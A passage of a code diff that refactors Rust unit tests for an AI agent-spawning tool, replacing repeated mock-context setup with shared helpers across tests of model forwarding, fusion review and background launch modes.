-                "prompt": "review this",
-                "subagent_type": "fusion"
-            });
+            let tool = AgentTool::new(bctx).with_test_fusion(scripted_fusion(
+                true,
+                sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+            ));
+            let mut input = fusion_review_input();
             for (k, v) in overrides.as_object().expect("object").clone() {
                 input[k] = v;
             }
             let label = input.to_string();
-            let _ = tool
-                .call(
-                    input,
-                    fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                    fresh_tx(),
-                )
-                .await;
+            let _ = tool.call(input, fresh_fusion_ctx(), fresh_tx()).await;
             let events = sink.events().await;
             let started = events.iter().filter(|e| e.name == AGENT_STARTED).count();
             let completed = events
@@ -4606,12 +4075,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn fusion_uses_injected_model_profile_fallback_when_context_profile_is_absent() {
         let spawner = arc_mock_spawner();
-        let mut bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let mut bctx = ctx_with_spawner(spawner);
         bctx.main_loop_model_profile_provider = Some(Arc::new(|model| {
             (model == "gpt-5.6-sol").then(|| "openai".to_string())
         }));
@@ -4620,21 +4084,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             sessions: std::sync::Mutex::new(Vec::new()),
         });
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_fusion_ctx();
         ctx.options.main_loop_model = "gpt-5.6-sol".into();
         ctx.options.model_profile = None;
 
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            ctx,
-            fresh_tx(),
-        )
-        .await
-        .expect("fusion call");
+        tool.call(fusion_review_input(), ctx, fresh_tx())
+            .await
+            .expect("fusion call");
 
         let seen = fusion
             .requests
@@ -4648,12 +4104,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn fusion_request_carries_the_live_switched_session_id() {
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let fusion = Arc::new(CapturingFusion {
             requests: std::sync::Mutex::new(Vec::new()),
             sessions: std::sync::Mutex::new(Vec::new()),
@@ -4670,20 +4121,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         // captured by request construction.
         session.lock().await.session_id = switched_session;
 
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_fusion_ctx();
         ctx.options.model_profile = Some("anthropic".into());
         ctx.session = Some(session);
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            ctx,
-            fresh_tx(),
-        )
-        .await
-        .expect("fusion call");
+        tool.call(fusion_review_input(), ctx, fresh_tx())
+            .await
+            .expect("fusion call");
 
         let seen = fusion
             .requests
@@ -4704,18 +4147,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[tokio::test]
     async fn fusion_agent_rejects_disallowed_cross_provider_before_executor_runs() {
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
-        let tool = AgentTool::new(wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ))
-        .with_test_fusion(fusion.clone());
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
+        let tool =
+            AgentTool::new(ctx_with_spawner(arc_mock_spawner())).with_test_fusion(fusion.clone());
 
         let error = tool
             .call(
@@ -4725,7 +4162,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                     "subagent_type": "fusion",
                     "cross_provider": true
                 }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_fusion_ctx(),
                 fresh_tx(),
             )
             .await
@@ -4738,13 +4175,8 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[test]
     fn fusion_agent_resolves_a_missing_parent_profile_from_the_executor() {
-        let parsed: AgentToolInput = serde_json::from_value(serde_json::json!({
-            "description": "deliberate",
-            "prompt": "review this",
-            "subagent_type": "fusion"
-        }))
-        .unwrap();
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let parsed: AgentToolInput = serde_json::from_value(fusion_review_input()).unwrap();
+        let ctx = fresh_agent_ctx();
         let fusion = ScriptedFusion {
             enabled: true,
             result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
@@ -4862,12 +4294,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[test]
     fn agent_without_fusion_services_advertises_no_panel_options() {
-        let tool = AgentTool::new(wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
+        let tool = AgentTool::new(ctx_with_spawner(arc_mock_spawner()));
         let schema = projection_value(tool.input_schema());
         let props = schema["properties"].as_object().unwrap();
         assert!(props.contains_key("prompt"));
@@ -5079,21 +4506,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
 
     #[tokio::test]
     async fn agent_tool_forwards_model_profile_across_launch_modes() {
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _guard = prompt_env_lock();
         for launch in ["sync", "async", "teammate"] {
             let spawner = arc_mock_spawner();
             if launch == "teammate" {
                 spawner.enable_teammates();
             }
-            let tool = AgentTool::new(wired_ctx(
-                spawner.clone(),
-                arc_mock_task_registry(),
-                arc_mock_mailbox(),
-                arc_mock_budget(u64::MAX),
-            ));
-            let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+            let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
+            let mut ctx = fresh_agent_ctx();
             ctx.options.main_loop_model = "claude-sonnet-4-5".into();
             ctx.options.model_profile = Some("anthropic".into());
             let mut input = json!({
@@ -5142,9 +4562,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn ordinary_mod_model_rewrite_preserves_and_updates_the_model_profile_pair() {
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _guard = prompt_env_lock();
         let _force = EnvVarRestore::set(branding::SUBAGENT_MODEL_FORCE_ENV, "0");
         for (rewrite, expected_model, expected_profile) in [
             (json!({}), Some("gpt-4o"), Some("openai")),
@@ -5163,18 +4581,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         ] {
             let spawner = arc_mock_spawner();
             spawner.script_agent_spawn_rewrite(rewrite);
-            let tool = AgentTool::new(wired_ctx(
-                spawner.clone(),
-                arc_mock_task_registry(),
-                arc_mock_mailbox(),
-                arc_mock_budget(u64::MAX),
-            ));
+            let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
             tool.call(
                 json!({
                     "description":"inspect", "prompt":"inspect",
                     "model":"gpt-4o", "model_profile":"openai",
                 }),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -5193,19 +4606,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         for rewrite in [json!({"model":null}), json!({"model_profile":42})] {
             let spawner = arc_mock_spawner();
             spawner.script_agent_spawn_rewrite(rewrite);
-            let tool = AgentTool::new(wired_ctx(
-                spawner.clone(),
-                arc_mock_task_registry(),
-                arc_mock_mailbox(),
-                arc_mock_budget(u64::MAX),
-            ));
+            let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
             let result = tool
                 .call(
                     json!({
                         "description":"inspect", "prompt":"inspect",
                         "model":"gpt-4o", "model_profile":"openai",
                     }),
-                    fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                    fresh_agent_ctx(),
                     fresh_tx(),
                 )
                 .await;
@@ -5217,9 +4625,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn profile_only_mod_rewrite_refreshes_selection_and_telemetry() {
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _guard = prompt_env_lock();
         let sink = Arc::new(telemetry::sinks::InMemorySink::new());
         let bus = Arc::new(AnalyticsBus::new());
         bus.attach_sink(sink.clone()).await;
@@ -5236,7 +4642,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 "subagent_type":"general-purpose",
                 "model":"sonnet", "model_profile":"anthropic",
             }),
-            fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+            fresh_agent_ctx(),
             fresh_tx(),
         )
         .await
@@ -5278,26 +4684,19 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn forced_model_inheritance_ignores_mod_model_profile_rewrites() {
-        let _guard = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _guard = prompt_env_lock();
         let _force = EnvVarRestore::set(branding::SUBAGENT_MODEL_FORCE_ENV, "1");
         let spawner = arc_mock_spawner();
         spawner.script_agent_spawn_rewrite(json!({
             "model":"gpt-4o", "model_profile":"openai",
         }));
-        let tool = AgentTool::new(wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
+        let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
         tool.call(
             json!({
                 "description":"inspect", "prompt":"inspect",
                 "model":"gpt-4o", "model_profile":"openai",
             }),
-            fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+            fresh_agent_ctx(),
             fresh_tx(),
         )
         .await
@@ -5314,13 +4713,8 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn agent_tool_rejects_profile_without_model() {
         let spawner = arc_mock_spawner();
-        let tool = AgentTool::new(wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
+        let ctx = fresh_agent_ctx();
         let error = tool
             .call(
                 json!({
@@ -5433,14 +4827,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn explicit_unknown_subagent_type_is_rejected_with_not_found() {
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = serde_json::json!({
             "description": "custom agent",
             "subagent_type": "my-custom-project-agent",
@@ -5475,20 +4864,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn omitted_subagent_type_spawns_general_purpose() {
         // Acquire the fork-gate lock. Omitted type is general-purpose regardless
         // of the 2.1.232 default-ON feature gate.
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
 
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         // No `subagent_type` key → omitted → general-purpose.
         let input = serde_json::json!({
             "description": "do anything",
@@ -5512,19 +4894,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // session model and a nested spawn against the immediate parent's model.
     #[tokio::test]
     async fn agent_tool_threads_main_loop_model_as_parent_override() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_agent_ctx();
         ctx.options.main_loop_model = "deepseek-flash".to_string();
         ctx.options.model_profile = Some("deepseek".to_string());
         let input = serde_json::json!({ "description": "do it", "prompt": "go" });
@@ -5546,19 +4921,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // as a parent override — the spawner then falls back to its own default.
     #[tokio::test]
     async fn agent_tool_placeholder_main_loop_model_is_not_threaded() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_FORK_SUBAGENT");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_agent_ctx();
         ctx.options.main_loop_model = "subagent".to_string();
         let input = serde_json::json!({ "description": "do it", "prompt": "go" });
         tool.call(input, ctx, fresh_tx()).await.expect("spawn ok");
@@ -5585,31 +4953,24 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 Some(self.0.lock().unwrap().clone())
             }
         }
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let gate = Arc::new(LiveGate(StdMutex::new("default".into())));
         let spawner = arc_mock_spawner();
-        let mut builtin = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let mut builtin = ctx_with_spawner(spawner.clone());
         builtin.permission_gate = Some(gate.clone());
         let tool = AgentTool::new(builtin);
         *gate.0.lock().unwrap() = "auto".into();
         for background in [false, true] {
             tool.call(
                 json!({"description":"review", "prompt":"inspect", "mode":"plan", "run_in_background":background}),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
             .unwrap();
         }
-        let mut nested = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut nested = fresh_agent_ctx();
         nested.trusted_effective_permission_mode = Some("plan".into());
         tool.call(
             json!({"description":"nested", "prompt":"inspect", "mode":"auto", "run_in_background":false}),
@@ -5649,19 +5010,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn async_launch_payload_has_resolved_model_and_threads_tool_use_id() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_agent_ctx();
         let tid = lingxi_core::types::ToolUseId::new();
         ctx.tool_use_id = Some(tid.clone());
         let input = serde_json::json!({
@@ -5696,14 +5050,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             "subagentType":"Explore", "prompt":"rewritten task",
             "description":"  inspect   changed files  ", "model":"haiku"
         }));
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
-        let mut ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let mut ctx = fresh_agent_ctx();
         let parent = lingxi_core::types::AgentId::new();
         ctx.agent_id = Some(parent);
         let result = tool
@@ -5748,19 +5097,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         let spawner = arc_mock_spawner();
         spawner.script_agent_spawn_answer(json!({"deny":"policy refused"}));
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner.clone(), registry.clone());
         let error = AgentTool::new(bctx)
             .call(
                 json!({
                     "subagent_type":"Explore", "description":"find files",
                     "prompt":"search", "run_in_background":true
                 }),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -5786,9 +5130,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn dispatch_async_marks_its_invoker_background_owned() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
 
         /// A no-op tool whose only job is to reach the gate. Not
@@ -5905,12 +5247,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         let registry = Arc::new(registry);
 
         let spawner = arc_mock_spawner();
-        let mut bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let mut bctx = ctx_with_spawner(spawner.clone());
         let gate = Arc::new(CapturingGate {
             seen_background_owned: std::sync::Mutex::new(None),
         });
@@ -5992,21 +5329,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn omitted_run_in_background_defaults_to_async() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let result = AgentTool::new(bctx)
             .call(
                 serde_json::json!({"description": "background default", "prompt": "go"}),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -6025,21 +5355,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn async_launched_tool_result_is_byte_exact_2_1_223() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let result = AgentTool::new(bctx)
             .call(
                 serde_json::json!({"description": "bg work", "prompt": "go"}),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -6098,9 +5421,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 None
             }
         }
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let gate = Arc::new(ReviewingGate(StdMutex::new(Vec::new())));
         for disposition in [
             HandbackDisposition::Send,
@@ -6141,17 +5462,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 0,
             );
             spawner.script_handback(state);
-            let mut builtin = wired_ctx(
-                spawner,
-                arc_mock_task_registry(),
-                arc_mock_mailbox(),
-                arc_mock_budget(u64::MAX),
-            );
+            let mut builtin = ctx_with_spawner(spawner);
             builtin.permission_gate = Some(gate.clone());
             let result = AgentTool::new(builtin)
                 .call(
                     json!({"description":"report", "prompt":"inspect", "run_in_background":false}),
-                    fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                    fresh_agent_ctx(),
                     fresh_tx(),
                 )
                 .await
@@ -6199,16 +5515,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             }
         }
 
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
-        let mut bctx = wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let mut bctx = ctx_with_spawner(arc_mock_spawner());
         bctx.permission_gate =
             Some(Arc::new(ReviewingGate) as Arc<dyn lingxi_core::host::PermissionGate>);
         let result = AgentTool::new(bctx)
@@ -6218,7 +5527,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                     "prompt": "go",
                     "run_in_background": false
                 }),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -6244,17 +5553,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn explicit_false_runs_agent_synchronously() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let result = AgentTool::new(bctx)
             .call(
                 serde_json::json!({
@@ -6262,7 +5564,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                     "prompt": "go",
                     "run_in_background": false
                 }),
-                fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_agent_ctx(),
                 fresh_tx(),
             )
             .await
@@ -6274,24 +5576,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn ordinary_agent_prompt_preserves_lone_utf16_units_into_spawn_and_result() {
         let spawner = arc_mock_spawner();
-        let tool = AgentTool::new(wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
+        let tool = AgentTool::new(ctx_with_spawner(spawner.clone()));
         let input = Utf16JsonProjection::parse(
             r#"{"description":"d","subagent_type":"general-purpose","prompt":"a\ud800b","run_in_background":false}"#,
         )
         .unwrap();
-        let result = <AgentTool as Tool>::call(
-            &tool,
-            input,
-            fresh_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .unwrap();
+        let result = <AgentTool as Tool>::call(&tool, input, fresh_agent_ctx(), fresh_tx())
+            .await
+            .unwrap();
 
         let expected = vec![b'a' as u16, 0xd800, b'b' as u16];
         let invocations = spawner.invocations();
@@ -6315,17 +5607,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn disable_background_tasks_env_forces_sync() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::set_var("LINGXI_DISABLE_BACKGROUND_TASKS", "1");
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner.clone(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner.clone());
         let tool = AgentTool::new(bctx);
         assert!(
             projection_value(tool.input_schema())["properties"]
@@ -6333,7 +5618,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 .is_none(),
             "disabled background sessions must not advertise the field"
         );
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let ctx = fresh_agent_ctx();
         let input = serde_json::json!({
             "description": "x",
             "prompt": "go",
@@ -6357,17 +5642,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // POSITIVE term `Y`), so an omitted `run_in_background` still launches async.
     #[test]
     fn fork_feature_flag_omits_run_in_background_from_advertised_schema() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let saved = std::env::var("LINGXI_FORK_SUBAGENT").ok();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "1");
-        let tool = AgentTool::new(wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
+        let tool = AgentTool::new(ctx_with_spawner(arc_mock_spawner()));
         let omitted = projection_value(tool.input_schema())["properties"]
             .get("run_in_background")
             .is_none();
@@ -6388,9 +5666,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     // gates background agents. This test pins the OLD behaviour as WRONG.
     #[test]
     fn pro_plan_does_not_hide_run_in_background_from_advertised_schema() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         let saved = std::env::var("LINGXI_FORK_SUBAGENT").ok();
         std::env::set_var("LINGXI_FORK_SUBAGENT", "false");
         lingxi_core::host::subscription::set_current_subscription(Some(
@@ -6400,12 +5676,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 ..lingxi_core::host::subscription::SubscriptionSnapshot::default()
             },
         ));
-        let tool = AgentTool::new(wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
+        let tool = AgentTool::new(ctx_with_spawner(arc_mock_spawner()));
         let present = projection_value(tool.input_schema())["properties"]
             .get("run_in_background")
             .is_some();
@@ -6426,9 +5697,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     #[allow(clippy::await_holding_lock)]
     async fn pro_plan_still_dispatches_agents_in_the_background() {
-        let _g = AGENT_PROMPT_ENV_LOCK
-            .lock()
-            .unwrap_or_else(|e| e.into_inner());
+        let _g = prompt_env_lock();
         std::env::remove_var("LINGXI_DISABLE_BACKGROUND_TASKS");
         lingxi_core::host::subscription::set_current_subscription(Some(
             lingxi_core::host::subscription::SubscriptionSnapshot {
@@ -6437,13 +5706,8 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 ..lingxi_core::host::subscription::SubscriptionSnapshot::default()
             },
         ));
-        let tool = AgentTool::new(wired_ctx(
-            arc_mock_spawner(),
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        ));
-        let ctx = fresh_ctx_with_registry(Arc::new(ToolRegistry::new()));
+        let tool = AgentTool::new(ctx_with_spawner(arc_mock_spawner()));
+        let ctx = fresh_agent_ctx();
         let result = tool
             .call(
                 serde_json::json!({
